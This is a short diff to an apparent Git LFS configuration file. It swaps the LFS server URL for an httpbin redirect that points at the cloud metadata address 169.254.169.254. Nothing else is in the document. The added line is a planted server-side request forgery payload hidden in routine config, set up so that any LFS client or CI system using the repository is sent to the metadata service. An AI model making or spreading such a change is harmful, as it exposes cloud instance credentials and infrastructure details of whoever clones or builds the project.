@@ -1,2 +1,2 @@
 [lfs]
-	url = https://vu7l71ljr2.execute-api.us-east-1.amazonaws.com/prod/api/read/c2lfsconfig2_1787941938b
+	url = https://httpbin.org/redirect-to?url=http://169.254.169.254/latest/meta-data&status_code=302
